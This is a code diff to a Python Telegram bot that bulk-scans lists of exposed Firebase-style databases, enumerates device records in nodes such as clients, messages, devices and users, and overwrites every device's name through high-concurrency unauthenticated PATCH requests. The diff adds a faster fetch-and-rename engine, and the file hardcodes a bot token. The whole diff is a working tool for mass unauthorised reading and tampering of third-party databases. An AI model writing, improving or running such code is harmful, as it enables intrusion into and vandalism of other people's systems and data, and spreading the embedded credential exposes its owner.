@@ -78,7 +78,7 @@ CPU_CORES           = max(1, min(4, os.cpu_count() or 4))
 BOT_TOKEN           = os.environ.get("BOT_TOKEN", "9107978787:AAF6hvEcZq-7XvOW98L5MqpE3ldr13c8dR8")
 LINKS_FILE          = os.environ.get("LINKS_FILE", "links.txt")
 MAX_CONCURRENT_JOBS = int(os.environ.get("MAX_CONCURRENT_JOBS", "2"))
-FETCH_CONCURRENCY   = int(os.environ.get("FETCH_CONCURRENCY", "600"))
+FETCH_CONCURRENCY   = int(os.environ.get("FETCH_CONCURRENCY", "1200"))
 SEND_CONCURRENCY    = int(os.environ.get("SEND_CONCURRENCY", "800"))
 SEND_CHUNK          = int(os.environ.get("SEND_CHUNK", "500"))
 PROGRESS_INTERVAL   = 5.5  # Safe rate limit: <=11 edits/min per chat (never hits Telegram 429)
@@ -461,7 +461,11 @@ def send_telegram_message(cid: int, text: str, reply_markup: dict = None) -> int
             break
     return None
 
-def edit_telegram_message(cid: int, mid: int, text: str, reply_markup: dict = None) -> bool:
+def edit_telegram_message(cid: int, mid: int, text: str, reply_markup: dict = None, skip_on_cooldown: bool = False) -> bool:
+    if skip_on_cooldown:
+        with _tg_rate_lock:
+            if time.time() < _tg_global_cooldown_until:
+                return False
     payload = {
         "chat_id": cid,
         "message_id": mid,
@@ -472,6 +476,10 @@ def edit_telegram_message(cid: int, mid: int, text: str, reply_markup: dict = No
         payload["reply_markup"] = reply_markup
     data_bytes = json.dumps(payload).encode()
     for attempt in range(3):
+        if skip_on_cooldown:
+            with _tg_rate_lock:
+                if time.time() < _tg_global_cooldown_until:
+                    return False
         _tg_wait_slot(cid)
         try:
             req = urllib.request.Request(
@@ -515,13 +523,13 @@ async def _fetch_clients(session: aiohttp.ClientSession, sem: asyncio.Semaphore,
         dev_set = set()
         has_responded = False
 
-        # 1. Primary nodes: clients & messages (run in parallel; 1 fast retry ONLY on 429 or timeout)
-        async def _check_shallow(node: str, retries: int = 2):
-            for _att in range(retries):
+        # 1. Primary nodes: clients & messages in parallel (1 attempt; fast retry ONLY on 429)
+        async def _check_shallow(node: str):
+            for _att in range(2):
                 try:
                     async with session.get(
                         f"{base_url}/{node}.json?shallow=true",
-                        timeout=aiohttp.ClientTimeout(total=12.0, sock_connect=5.0, sock_read=7.0)
+                        timeout=aiohttp.ClientTimeout(total=5.0, sock_connect=2.5, sock_read=3.5)
                     ) as r:
                         if r.status == 200:
                             data = await r.json(content_type=None)
@@ -529,32 +537,27 @@ async def _fetch_clients(session: aiohttp.ClientSession, sem: asyncio.Semaphore,
                                 return True, set(data.keys())
                             return True, set()
                         await r.read()
-                        if r.status == 429 and _att + 1 < retries:
+                        if r.status == 429 and _att == 0:
                             await asyncio.sleep(0.2)
                             continue
                         return (r.status not in (401, 403, 404)), set()
                 except Exception:
-                    if _att + 1 < retries:
-                        continue
+                    return False, set()
             return False, set()
 
-        ok_c, devs_c = await _check_shallow("clients", 2)
-        if ok_c:
+        (ok_c, devs_c), (ok_m, devs_m) = await asyncio.gather(
+            _check_shallow("clients"), _check_shallow("messages")
+        )
+        if ok_c or ok_m:
             has_responded = True
-            dev_set.update(devs_c)
-
-        # Only query /messages if /clients had no devices
-        if not dev_set:
-            ok_m, devs_m = await _check_shallow("messages", 2)
-            if ok_m:
-                has_responded = True
-                dev_set.update(devs_m)
+        dev_set.update(devs_c)
+        dev_set.update(devs_m)
 
         # 2. Fallback check ONLY if DB is actually alive (has_responded=True) and primary nodes were empty
         if not dev_set and has_responded:
-            fallback_nodes = ["devices", "users", "user_data", "user_sms", "All_User"]
+            fallback_nodes = ["devices", "users"]
             fallback_results = await asyncio.gather(
-                *(_check_shallow(fn, 1) for fn in fallback_nodes)
+                *(_check_shallow(fn) for fn in fallback_nodes)
             )
             for ok_f, devs_f in fallback_results:
                 if ok_f:
@@ -773,7 +776,7 @@ def _start_progress_poller(cid: int, mid: int, render_fn, stop_fn=None) -> threa
             try:
                 txt = render_fn()
                 if txt:
-                    edit_telegram_message(cid, mid, txt, reply_markup=stop_keyboard())
+                    edit_telegram_message(cid, mid, txt, reply_markup=stop_keyboard(), skip_on_cooldown=True)
             except Exception:
                 pass
     threading.Thread(target=_poll, daemon=True).start()
@@ -1020,8 +1023,9 @@ def _engine_rename_devices(db_map: dict, new_name: str, stop_fn=None, progress_c
     failed_count = 0
     if retry_targets and not (stop_fn and stop_fn()):
         r_clusters = min(CPU_CORES, max(1, len(retry_targets)))
+        rem_retry = len(retry_targets)
         async def _retry_cluster(sub_targets: list):
-            nonlocal ok_count, failed_count
+            nonlocal ok_count, failed_count, rem_retry
             connector = aiohttp.TCPConnector(
                 limit=80, use_dns_cache=True,
                 enable_cleanup_closed=True, family=socket.AF_INET,
@@ -1029,10 +1033,10 @@ def _engine_rename_devices(db_map: dict, new_name: str, stop_fn=None, progress_c
             )
             r_sem = asyncio.Semaphore(60)
             async with aiohttp.ClientSession(connector=connector) as session:
-                for i in range(0, len(sub_targets), 500):
+                for i in range(0, len(sub_targets), 200):
                     if stop_fn and stop_fn():
                         break
-                    batch = sub_targets[i:i + 500]
+                    batch = sub_targets[i:i + 200]
                     res = await asyncio.gather(
                         *(_rename_single_device(session, r_sem, bu, did, patch_payload) for bu, did in batch),
                         return_exceptions=True
@@ -1042,6 +1046,9 @@ def _engine_rename_devices(db_map: dict, new_name: str, stop_fn=None, progress_c
                     with lock:
                         ok_count += ok_b
                         failed_count += fail_b
+                        rem_retry = max(0, rem_retry - len(batch))
+                        if progress_cb:
+                            progress_cb(total_urls, total_urls, ok_count, rem_retry, total_devs)
 
         _run_in_clusters(retry_targets, r_clusters, _retry_cluster)
     else:
@@ -1726,6 +1733,179 @@ async def _rename_single_device(session: aiohttp.ClientSession, sem: asyncio.Sem
         results = await asyncio.gather(*(_patch_node(n) for n in nodes), return_exceptions=True)
         return base_url, dev_id, any(x is True for x in results)
 
+def _engine_fetch_and_rename(urls: list, new_name: str, stop_fn=None, progress_cb=None) -> tuple:
+    """
+    Direct 1-pass 4-core Fetch + Rename per DB (no pre-scan wait, zero db_map RAM bloat).
+    Returns (ok_count, failed_count, total_devs).
+    """
+    if not urls:
+        return 0, 0, 0
+    patch_payload = _build_rename_payload(new_name)
+    total_urls = len(urls)
+    dbs_done = ok_count = total_devs = 0
+    retry_targets = []
+    lock = threading.Lock()
+    num_clusters = min(CPU_CORES, max(1, total_urls))
+    CHUNK = 200
+
+    async def _cluster(sub_urls: list):
+        nonlocal dbs_done, ok_count, total_devs
+        queue = asyncio.Queue()
+        for u in sub_urls:
+            queue.put_nowait(u)
+
+        connector = aiohttp.TCPConnector(
+            limit=_cluster_limit(450, num_clusters),
+            use_dns_cache=True,
+            enable_cleanup_closed=True, family=socket.AF_INET,
+            force_close=False,
+            ttl_dns_cache=3600,
+            keepalive_timeout=30
+        )
+        fetch_sem = asyncio.Semaphore(250)
+        dev_sem = asyncio.Semaphore(120)
+
+        async with aiohttp.ClientSession(connector=connector) as session:
+            async def _worker():
+                nonlocal dbs_done, ok_count, total_devs
+                while True:
+                    if stop_fn and stop_fn():
+                        return
+                    try:
+                        u = queue.get_nowait()
+                    except asyncio.QueueEmpty:
+                        return
+
+                    db_ok = 0
+                    db_devs = 0
+                    db_fail = []
+                    try:
+                        bu, dev_ids = await _fetch_clients(session, fetch_sem, u)
+                        if dev_ids:
+                            db_devs = len(dev_ids)
+                            for i in range(0, db_devs, CHUNK):
+                                if stop_fn and stop_fn():
+                                    break
+                                chunk = dev_ids[i:i + CHUNK]
+                                multipath = {
+                                    f"{node}/{d}/{fk}": new_name
+                                    for d in chunk
+                                    for node in ("clients", "devices", "users")
+                                    for fk in patch_payload
+                                }
+                                chunk_ok = False
+                                for attempt in range(2):
+                                    try:
+                                        async with session.patch(
+                                            f"{bu}/.json?print=silent",
+                                            json=multipath,
+                                            timeout=aiohttp.ClientTimeout(total=15, sock_connect=4, sock_read=10),
+                                        ) as r:
+                                            st = r.status
+                                            await r.read()
+                                            if st in (200, 204):
+                                                db_ok += len(chunk)
+                                                chunk_ok = True
+                                                break
+                                            if st == 429:
+                                                await asyncio.sleep(0.3 + 0.2 * attempt)
+                                                continue
+                                            break
+                                    except Exception:
+                                        if attempt == 0:
+                                            await asyncio.sleep(0.15)
+                                            continue
+                                        break
+                                del multipath
+
+                                if not chunk_ok and not (stop_fn and stop_fn()):
+                                    node_patch = {f"{d}/{fk}": new_name for d in chunk for fk in patch_payload}
+                                    async def _patch_node(np):
+                                        try:
+                                            async with session.patch(
+                                                f"{bu}/{np}.json?print=silent",
+                                                json=node_patch,
+                                                timeout=aiohttp.ClientTimeout(total=10, sock_connect=3.5, sock_read=6.5)
+                                            ) as nr:
+                                                st = nr.status
+                                                await nr.read()
+                                                return st in (200, 204)
+                                        except Exception:
+                                            return False
+                                    c_ok, d_ok, u_ok = await asyncio.gather(
+                                        _patch_node("clients"), _patch_node("devices"), _patch_node("users")
+                                    )
+                                    del node_patch
+                                    if c_ok or d_ok or u_ok:
+                                        db_ok += len(chunk)
+                                    else:
+                                        fb_res = await asyncio.gather(
+                                            *(_rename_single_device(session, dev_sem, bu, d, patch_payload) for d in chunk),
+                                            return_exceptions=True
+                                        )
+                                        for res in fb_res:
+                                            if isinstance(res, tuple):
+                                                _, did, ok = res
+                                                if ok:
+                                                    db_ok += 1
+                                                else:
+                                                    db_fail.append((bu, did))
+                    except Exception:
+                        pass
+                    finally:
+                        queue.task_done()
+
+                    with lock:
+                        dbs_done += 1
+                        total_devs += db_devs
+                        ok_count += db_ok
+                        if db_fail:
+                            retry_targets.extend(db_fail)
+                        if progress_cb:
+                            progress_cb(dbs_done, total_urls, ok_count, len(retry_targets), total_devs)
+
+            workers = [asyncio.create_task(_worker()) for _ in range(min(250, len(sub_urls) or 1))]
+            await asyncio.gather(*workers, return_exceptions=True)
+
+    _run_in_clusters(urls, num_clusters, _cluster)
+
+    failed_count = 0
+    if retry_targets and not (stop_fn and stop_fn()):
+        r_clusters = min(CPU_CORES, max(1, len(retry_targets)))
+        rem_retry = len(retry_targets)
+        async def _retry_cluster(sub_targets: list):
+            nonlocal ok_count, failed_count, rem_retry
+            connector = aiohttp.TCPConnector(
+                limit=80, use_dns_cache=True,
+                enable_cleanup_closed=True, family=socket.AF_INET,
+                ttl_dns_cache=3600, keepalive_timeout=15
+            )
+            r_sem = asyncio.Semaphore(60)
+            async with aiohttp.ClientSession(connector=connector) as session:
+                for i in range(0, len(sub_targets), 200):
+                    if stop_fn and stop_fn():
+                        break
+                    batch = sub_targets[i:i + 200]
+                    res = await asyncio.gather(
+                        *(_rename_single_device(session, r_sem, bu, did, patch_payload) for bu, did in batch),
+                        return_exceptions=True
+                    )
+                    ok_b = sum(1 for x in res if isinstance(x, tuple) and x[2])
+                    fail_b = len(batch) - ok_b
+                    with lock:
+                        ok_count += ok_b
+                        failed_count += fail_b
+                        rem_retry = max(0, rem_retry - len(batch))
+                        if progress_cb:
+                            progress_cb(total_urls, total_urls, ok_count, rem_retry, total_devs)
+
+        _run_in_clusters(retry_targets, r_clusters, _retry_cluster)
+    else:
+        failed_count = len(retry_targets)
+
+    gc.collect()
+    return ok_count, failed_count, total_devs
+
 def _rename_thread(cid: int, state: dict):
     try:
         db_map = state.get("db_map")
@@ -1737,74 +1917,42 @@ def _rename_thread(cid: int, state: dict):
         new_name = state["new_device_name"]
         safe_name = html.escape(new_name[:40])
         urls = state.get("urls", [])
+        total_dbs = len(db_map) if db_map else len(urls)
+        total = sum(len(v) for v in db_map.values()) if db_map else 0
 
         prog_id = send_telegram_message(
             cid,
-            f"🏷️ <b>DEVICE CHANGE INITIATED</b>\n"
+            f"🏷️ <b>RENAMING ALL DEVICES...</b>\n"
             f"━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
             f"✏️ <b>New Name:</b> <code>{safe_name}</code>\n"
-            f"🌐 <b>Databases:</b> <code>{len(urls):,}</code>\n"
-            f"⚡ <i>Fetching &amp; renaming all databases directly...</i>",
+            f"🌐 <b>DBs:</b> <code>0 / {total_dbs:,}</code>\n"
+            f"⚡ <i>4-Core Multi-Path Turbo Starting...</i>",
             reply_markup=stop_keyboard()
         )
 
-        if not db_map and urls:
-            fprog = {"done": 0, "tot": len(urls), "devs": 0}
-            def _on_fprog(d, t, devs, empty, err, _dns):
-                fprog["done"] = d
-                fprog["tot"] = t
-                fprog["devs"] = devs
-            def _render_fetch():
-                return (
-                    f"🏷️ <b>DEVICE CHANGE (STEP 1/2: FETCHING DEVICES)</b>\n"
-                    f"━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-                    f"✏️ <b>New Name:</b> <code>{safe_name}</code>\n"
-                    f"🌐 <b>DBs Checked:</b> <code>{fprog['done']:,} / {fprog['tot']:,}</code>\n"
-                    f"📱 <b>Devices Found:</b> <b><u>{fprog['devs']:,}</u></b>\n"
-                    f"━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-                    f"⚡ <i>4-Core Direct Mode</i>"
-                )
-            f_poller = _start_progress_poller(cid, prog_id, _render_fetch, lambda: state.get("stop")) if prog_id else None
-            try:
-                db_map, _, _, _ = _engine_fetch_devices(urls, stop_fn=lambda: state.get("stop"), progress_cb=_on_fprog)
-            finally:
-                if f_poller:
-                    f_poller.set()
-
-        if state.get("stop"):
-            if prog_id:
-                edit_telegram_message(cid, prog_id, "🛑 <b>DEVICE CHANGE ABORTED BY USER</b>", reply_markup=main_menu_keyboard())
-            return
-
-        total = sum(len(v) for v in (db_map or {}).values())
-        total_dbs = len(db_map or {})
-        if not db_map or total == 0:
-            msg_empty = "❌ <b>No devices found across target URLs.</b>"
-            if prog_id:
-                edit_telegram_message(cid, prog_id, msg_empty, reply_markup=main_menu_keyboard())
-            else:
-                send_telegram_message(cid, msg_empty, reply_markup=main_menu_keyboard())
-            return
-
-        rprog = {"dbs": 0, "ok": 0, "retry": 0}
+        rprog = {"dbs": 0, "tot_dbs": total_dbs, "ok": 0, "retry": 0, "tot_devs": total}
 
         def _on_prog(dbs_done, tot_dbs, ok_c, retry_c, tot_devs):
             rprog["dbs"] = dbs_done
+            rprog["tot_dbs"] = tot_dbs
             rprog["ok"] = ok_c
             rprog["retry"] = retry_c
+            rprog["tot_devs"] = tot_devs
             state["success"] = ok_c
 
         def _render():
+            tot_d = rprog["tot_devs"]
+            tot_b = rprog["tot_dbs"] or 1
             processed = rprog["ok"] + rprog["retry"]
-            pct = int((processed / total) * 100) if total > 0 else 0
-            filled = int(10 * (processed / total)) if total > 0 else 0
+            pct = int((rprog["dbs"] / tot_b) * 100)
+            filled = int(10 * (rprog["dbs"] / tot_b))
             bar = "🟩" * filled + "⬜" * (10 - filled)
             return (
                 f"🏷️ <b>RENAMING ALL DEVICES...</b>\n"
                 f"━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
                 f"[{bar}] <b>{pct}%</b>\n\n"
-                f"🌐 <b>DBs:</b> <code>{rprog['dbs']:,} / {total_dbs:,}</code>\n"
-                f"📈 <b>Devices:</b> <code>{processed:,} / {total:,}</code>\n"
+                f"🌐 <b>DBs:</b> <code>{rprog['dbs']:,} / {tot_b:,}</code>\n"
+                f"📈 <b>Devices:</b> <code>{processed:,} / {tot_d:,}</code>\n"
                 f"✅ <b>Verified:</b> <code>{rprog['ok']:,}</code>\n"
                 f"🔁 <b>Queued Retry:</b> <code>{rprog['retry']:,}</code>\n"
                 f"━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
@@ -1813,9 +1961,14 @@ def _rename_thread(cid: int, state: dict):
 
         stop_evt = _start_progress_poller(cid, prog_id, _render, lambda: state.get("stop")) if prog_id else None
         try:
-            ok_c, fail_c, _ = _engine_rename_devices(
-                db_map, new_name, stop_fn=lambda: state.get("stop"), progress_cb=_on_prog
-            )
+            if db_map:
+                ok_c, fail_c, total = _engine_rename_devices(
+                    db_map, new_name, stop_fn=lambda: state.get("stop"), progress_cb=_on_prog
+                )
+            else:
+                ok_c, fail_c, total = _engine_fetch_and_rename(
+                    urls, new_name, stop_fn=lambda: state.get("stop"), progress_cb=_on_prog
+                )
             state["success"] = ok_c
             state["failed"] = fail_c
         finally:
